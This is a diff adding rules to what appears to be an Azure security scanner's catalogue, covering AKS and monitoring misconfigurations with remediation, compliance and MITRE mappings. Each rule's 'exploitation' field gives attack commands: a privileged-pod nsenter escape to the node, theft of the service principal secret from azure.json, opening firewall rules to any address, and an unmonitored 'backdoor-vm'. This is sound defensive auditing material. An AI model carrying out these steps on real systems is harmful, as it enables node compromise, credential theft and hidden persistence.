+    exploitation: "Check version: az aks show --resource-group {rg} --name {cluster} --query 'kubernetesVersion'. Research CVEs for the running version. For example, CVE-2021-25741 (symlink exchange) for path traversal, CVE-2022-3172 (API server request smuggling). Use kube-hunter or trivy to scan for known vulnerabilities in the cluster version."
+    compliance:
+      - "CIS-AZURE-9.5"
+      - "SOC2-CC7.1"
+      - "PCI-DSS-6.2"
+    mitre_attack:
+      - "T1190"
+      - "T1610"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/aks/supported-kubernetes-versions"
+      - "https://learn.microsoft.com/en-us/azure/aks/upgrade-cluster"
+
+  - id: CR-AZ-AKS-006
+    title: "AKS pod security policy not enforced"
+    severity: medium
+    service: aks
+    resource_type: managed_cluster
+    description: "AKS cluster does not enforce pod security standards or admission policies. Pods can run as root, use host networking, mount host paths, and use privileged mode without restrictions."
+    impact: "Without pod security enforcement, containers can run with dangerous capabilities including root access, host networking, host PID namespace, and privileged mode. This facilitates container escape and node compromise."
+    remediation: "Implement Azure Policy for AKS: az aks enable-addons --resource-group {rg} --name {cluster} --addons azure-policy. Apply built-in policies: 'Kubernetes cluster should not allow privileged containers', 'Kubernetes cluster pods should only use approved host network and port range'. Or use Pod Security Standards (PSS) admission controller."
+    exploitation: "Without pod security policies, deploy a privileged container: kubectl run priv --image=alpine --overrides='{\"spec\":{\"containers\":[{\"name\":\"priv\",\"image\":\"alpine\",\"securityContext\":{\"privileged\":true}}]}}'. From the privileged container, escape to the node: nsenter --target 1 --mount --uts --ipc --net --pid -- bash. Full node access, including kubelet credentials and other pod secrets."
+    compliance:
+      - "CIS-AZURE-9.6"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-6.5"
+    mitre_attack:
+      - "T1610"
+      - "T1611"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/aks/use-pod-security-on-azure-policy"
+      - "https://learn.microsoft.com/en-us/azure/aks/policy-reference"
+
+  - id: CR-AZ-AKS-007
+    title: "AKS Kubernetes dashboard enabled"
+    severity: high
+    service: aks
+    resource_type: managed_cluster
+    description: "The Kubernetes dashboard is enabled on the AKS cluster. The dashboard provides a web UI for cluster management that can be exploited for unauthorized access if not properly secured."
+    impact: "The Kubernetes dashboard with default permissions can expose cluster secrets, allow container deployment, and modify configurations. Historical attacks like the Tesla cryptojacking incident exploited unsecured dashboards."
+    remediation: "Disable the dashboard: az aks disable-addons --resource-group {rg} --name {cluster} --addons kube-dashboard. For Kubernetes 1.19+, the dashboard is not installed by default. Use Azure Portal or kubectl for cluster management instead."
+    exploitation: "Check if dashboard is enabled: az aks show --resource-group {rg} --name {cluster} --query 'addonProfiles.kubeDashboard'. If enabled, proxy the dashboard: az aks browse --resource-group {rg} --name {cluster}. If RBAC is weak, the dashboard service account may have broad permissions. Access secrets: navigate to Secrets in the UI. Deploy containers: use Create in the UI to deploy attacker images."
+    compliance:
+      - "CIS-AZURE-9.7"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-2.2"
+    mitre_attack:
+      - "T1610"
+      - "T1613"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/aks/kubernetes-dashboard"
+
+  - id: CR-AZ-AKS-008
+    title: "AKS not using managed identities"
+    severity: medium
+    service: aks
+    resource_type: managed_cluster
+    description: "AKS cluster is using service principal credentials instead of managed identities for Azure resource access. Service principal secrets must be manually rotated and can be leaked."
+    impact: "Service principal credentials stored in AKS configuration can be extracted and used to access Azure resources. Unlike managed identities, service principal secrets require manual rotation and can be shared or exposed."
+    remediation: "Migrate to managed identity: az aks update --resource-group {rg} --name {cluster} --enable-managed-identity. For new clusters: az aks create --resource-group {rg} --name {cluster} --enable-managed-identity. Use Workload Identity for pod-level Azure access."
+    exploitation: "Check identity type: az aks show --resource-group {rg} --name {cluster} --query 'servicePrincipalProfile'. If using service principal, the secret is accessible from AKS nodes. From a compromised node, extract the SP secret from /etc/kubernetes/azure.json. Use the credentials: az login --service-principal -u {appId} -p {password} --tenant {tenant}. Access any Azure resource the SP is authorized for."
+    compliance:
+      - "CIS-AZURE-9.8"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.6"
+    mitre_attack:
+      - "T1552.001"
+      - "T1078.004"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/aks/use-managed-identity"
+      - "https://learn.microsoft.com/en-us/azure/aks/workload-identity-overview"
+
+  # ============================================================================
+  # MONITOR RULES (CR-AZ-MON-001 through CR-AZ-MON-005)
+  # ============================================================================
+
+  - id: CR-AZ-MON-001
+    title: "Diagnostic settings not configured"
+    severity: high
+    service: monitor
+    resource_type: diagnostic_settings
+    description: "Azure resources do not have diagnostic settings configured to send logs and metrics to a monitoring destination (Log Analytics workspace, storage account, or Event Hub). Activity logs, resource logs, and metrics are not collected."
+    impact: "Without diagnostic settings, resource-level operations are not logged. Security incidents involving Azure resources cannot be investigated. There is no audit trail for data access, configuration changes, or authentication events."
+    remediation: "Configure diagnostic settings for all critical resources: az monitor diagnostic-settings create --resource {resource-id} --name diagnostics --workspace {workspace-id} --logs '[{\"categoryGroup\":\"allLogs\",\"enabled\":true}]' --metrics '[{\"category\":\"AllMetrics\",\"enabled\":true}]'. Use Azure Policy to enforce diagnostic settings."
+    exploitation: "Check for missing diagnostic settings: az monitor diagnostic-settings list --resource {resource-id}. Without diagnostics, perform operations without cloud-native logging. Modify resources, access data, and change configurations with no audit trail beyond the Activity Log (which only captures control plane operations, not data plane)."
+    compliance:
+      - "CIS-AZURE-5.1"
+      - "SOC2-CC7.2"
+      - "PCI-DSS-10.1"
+    mitre_attack:
+      - "T1562.008"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/azure-monitor/essentials/diagnostic-settings"
+      - "https://learn.microsoft.com/en-us/azure/azure-monitor/essentials/create-diagnostic-settings"
+
+  - id: CR-AZ-MON-002
+    title: "Azure Defender not enabled for all services"
+    severity: high
+    service: monitor
+    resource_type: security_center
+    description: "Microsoft Defender for Cloud is not enabled at the Standard tier for all resource types (Servers, SQL, Storage, App Service, Key Vault, DNS, Resource Manager, Containers). Free tier provides only basic security posture management."
+    impact: "Without Defender for Cloud Standard tier, there is no advanced threat detection for Azure resources. Zero-day exploits, anomalous behaviors, brute-force attacks, and malware are not detected. Only basic security recommendations are available."
+    remediation: "Enable Defender for all services: az security pricing create --name VirtualMachines --tier Standard && az security pricing create --name SqlServers --tier Standard && az security pricing create --name StorageAccounts --tier Standard && az security pricing create --name AppServices --tier Standard && az security pricing create --name KeyVaults --tier Standard."
+    exploitation: "Check Defender pricing tier: az security pricing list --query '[].{Name:name,Tier:pricingTier}'. Services on 'Free' tier have no behavioral threat detection. Attack resources without Defender: execute malware on VMs, perform SQL injection, access storage anomalously, deploy malicious containers - none trigger Defender alerts."
+    compliance:
+      - "CIS-AZURE-5.2"
+      - "SOC2-CC7.1"
+      - "PCI-DSS-11.4"
+    mitre_attack:
+      - "T1562.001"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/defender-for-cloud/defender-for-cloud-introduction"
+      - "https://learn.microsoft.com/en-us/azure/defender-for-cloud/enable-enhanced-security"
+
+  - id: CR-AZ-MON-003
+    title: "Activity log alerts not configured"
+    severity: medium
+    service: monitor
+    resource_type: activity_log_alert
+    description: "Azure Activity Log alerts are not configured for critical operations such as creating/modifying Network Security Groups, SQL firewall rules, security policies, or IAM role assignments."
+    impact: "Without activity log alerts, critical security-relevant operations occur without real-time notification. An attacker can modify NSG rules, disable security features, or escalate privileges without triggering alerts."
+    remediation: "Create activity log alerts for critical operations: az monitor activity-log alert create --resource-group {rg} --name 'NSG-Modified' --condition category=Administrative and operationName=Microsoft.Network/networkSecurityGroups/write --action-group {ag-id}. Configure alerts for: NSG changes, SQL firewall changes, policy assignments, role assignments, Key Vault access policy changes."
+    exploitation: "Check existing alerts: az monitor activity-log alert list. Without alerts, perform high-risk operations silently: open NSG ports (az network nsg rule create --access Allow --source-address-prefix '*'), add SQL firewall rules (az sql server firewall-rule create --start-ip-address 0.0.0.0), or modify role assignments. No real-time notification is triggered."
+    compliance:
+      - "CIS-AZURE-5.3"
+      - "CIS-AZURE-5.4"
+      - "SOC2-CC7.2"
+      - "PCI-DSS-10.6"
+    mitre_attack:
+      - "T1562.008"
+      - "T1098"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/azure-monitor/alerts/activity-log-alerts"
+      - "https://learn.microsoft.com/en-us/azure/azure-monitor/alerts/alerts-activity-log"
+
+  - id: CR-AZ-MON-004
+    title: "Log Analytics workspace not configured"
+    severity: medium
+    service: monitor
+    resource_type: log_analytics_workspace
+    description: "No Log Analytics workspace is configured for centralized log collection and analysis. Without a workspace, logs from Azure resources, VMs, and security services have no central aggregation point."
+    impact: "Without centralized logging, security events are scattered across individual resources. Correlation of events across services is impossible. SIEM integration, threat hunting, and incident response capabilities are severely limited."
+    remediation: "Create a Log Analytics workspace: az monitor log-analytics workspace create --resource-group {rg} --workspace-name {name} --location {location} --retention-time 90. Configure all resources to send logs to the workspace. Connect Microsoft Defender for Cloud to the workspace."
+    exploitation: "Check for Log Analytics workspaces: az monitor log-analytics workspace list. Without centralized logging, attacks across multiple Azure services cannot be correlated. Each resource must be investigated individually. There is no KQL query capability for threat hunting. Use this fragmentation to avoid detection: spread attack activities across services that log to different destinations."
+    compliance:
+      - "CIS-AZURE-5.5"
+      - "SOC2-CC7.2"
+      - "PCI-DSS-10.5"
+    mitre_attack:
+      - "T1562.008"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/azure-monitor/logs/log-analytics-workspace-overview"
+
+  - id: CR-AZ-MON-005
+    title: "Security Center auto-provisioning disabled"
+    severity: medium
+    service: monitor
+    resource_type: security_center
+    description: "Microsoft Defender for Cloud auto-provisioning of the monitoring agent (Log Analytics agent or Azure Monitor Agent) is disabled. Without auto-provisioning, new VMs do not automatically receive security monitoring."
+    impact: "New VMs deployed without auto-provisioning lack security monitoring agents. They are invisible to Defender for Cloud, have no vulnerability assessment, and generate no security alerts. This creates blind spots that grow with each new deployment."
+    remediation: "Enable auto-provisioning: az security auto-provisioning-setting update --name default --auto-provision On. Configure the target workspace: Azure portal > Defender for Cloud > Environment settings > Auto provisioning > Log Analytics agent > On."
+    exploitation: "Check auto-provisioning: az security auto-provisioning-setting show --name default. With auto-provisioning disabled, deploy new VMs knowing they lack monitoring: az vm create --resource-group {rg} --name backdoor-vm --image UbuntuLTS. The new VM has no Defender agent, no vulnerability scanning, and no behavioral detection. Use it as an unmonitored staging point."
+    compliance:
+      - "CIS-AZURE-5.2"
+      - "SOC2-CC7.1"
+      - "PCI-DSS-11.4"
+    mitre_attack:
+      - "T1562.001"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/defender-for-cloud/enable-data-collection"
+      - "https://learn.microsoft.com/en-us/azure/defender-for-cloud/auto-deploy-azure-monitoring-agent"
